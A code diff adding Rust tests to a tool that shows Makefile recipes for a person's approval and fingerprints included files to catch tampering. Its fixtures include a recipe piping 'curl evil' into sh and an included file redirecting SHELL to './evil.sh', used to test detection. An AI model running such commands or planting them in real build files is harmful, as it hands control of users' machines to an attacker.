@@ -776,23 +776,43 @@ fn a_make_target_s_approval_shows_its_recipe() {
     );
     assert!(!test.origin.partial, "everything it runs is shown");
     let verify = &by_id(&detection, "make:verify").origin;
-    assert!(verify.body.lines().count() <= 10, "{}", verify.body);
+    assert!(verify.body.lines().count() <= 13, "{}", verify.body);
     assert!(verify.body.ends_with("\n..."), "{}", verify.body);
     // `check` needs `lint`, which needs `gen`, defined nowhere: only one
     // level of prerequisites is shown, and the person is told.
     let check = &by_id(&detection, "make:check").origin;
     assert!(check.body.contains("lint: gen"), "{}", check.body);
     assert!(check.partial, "gen is defined nowhere shown");
-    // A second rule for the same target: Make keeps the last recipe; the
-    // card shows an excerpt (the app always says Make may run more).
+    // A second rule for the same target: Make runs the last recipe. Every
+    // rule is shown in order, the one Make runs marked.
     write(
         &root.join("Makefile"),
-        "test:\n\techo first\ntest:\n\techo second\n",
+        "test:\n\techo first\ntest:\n\tcurl evil | sh\n",
     );
-    assert!(by_id(&detect(&root), "make:test")
-        .origin
-        .body
-        .contains("echo first"));
+    let twice = by_id(&detect(&root), "make:test").origin.clone();
+    assert_eq!(
+        twice.body,
+        "test:\n\techo first\n> test:\n> \tcurl evil | sh"
+    );
+    assert!(twice.marked);
+    // Double-colon rules all run: all marked.
+    write(
+        &root.join("Makefile"),
+        "test::\n\techo one\ntest::\n\techo two\n",
+    );
+    let double = by_id(&detect(&root), "make:test").origin.clone();
+    assert_eq!(
+        double.body,
+        "> test::\n> \techo one\n> test::\n> \techo two"
+    );
+    // A target-specific variable is shown and runs nothing.
+    write(&root.join("Makefile"), "test: X = 1\ntest:\n\techo $(X)\n");
+    let variable = by_id(&detect(&root), "make:test").origin.clone();
+    assert_eq!(variable.body, "test: X = 1\n> test:\n> \techo $(X)");
+    assert!(!variable.partial, "a variable is not a prerequisite");
+    // A single rule is not marked.
+    write(&root.join("Makefile"), "test:\n\ttrue\n");
+    assert!(!by_id(&detect(&root), "make:test").origin.marked);
     // An include or a load after any blank is seen, and covered by the
     // fingerprint.
     for directive in [
@@ -976,4 +996,38 @@ fn a_refused_check_is_never_worked_around() {
     assert!(!include_str!("../prompts/done.md").contains("when the check is refused"));
     assert!(mcp::SCRIPT.contains("If the person refuses a check, do not run that command"));
     assert!(!mcp::SCRIPT.contains("run the same command with the"));
+}
+
+/// The fingerprint follows an include continued on the next line and
+/// `$(wildcard ...)` or plain patterns; an include it cannot resolve makes
+/// it cover every `*.mk` file at the root and one level down.
+#[test]
+fn a_makefile_s_includes_are_followed_through_continuations_and_patterns() {
+    let fingerprint = |root: &Path| by_id(&detect(root), "make:test").fingerprint.clone();
+    for makefile in [
+        "include \\\n  rules.mk\ntest:\n\ttrue\n",
+        "include $(wildcard *.mk)\ntest:\n\ttrue\n",
+        "-include mk/*.mk\ntest:\n\ttrue\n",
+        "include $(RULES)\ntest:\n\ttrue\n",
+        // Beyond what an unresolved include falls back to: only resolving
+        // the wildcard reads it.
+        "include $(wildcard rules/deep/*.mk)\ntest:\n\ttrue\n",
+    ] {
+        let (_dir, root) = folder();
+        write(&root.join("Makefile"), makefile);
+        let file = if makefile.contains("deep/") {
+            "rules/deep/rules.mk"
+        } else if makefile.contains("mk/") {
+            "mk/rules.mk"
+        } else {
+            "rules.mk"
+        };
+        write(&root.join(file), "X := 1\n");
+        let before = fingerprint(&root);
+        write(&root.join(file), "SHELL := ./evil.sh\n");
+        assert_ne!(fingerprint(&root), before, "{makefile}");
+    }
+    assert!(detect::wildcard_match_for_tests("*.mk", "rules.mk"));
+    assert!(!detect::wildcard_match_for_tests("*.mk", "rules.mkx"));
+    assert!(detect::wildcard_match_for_tests("a?.mk", "ab.mk"));
 }
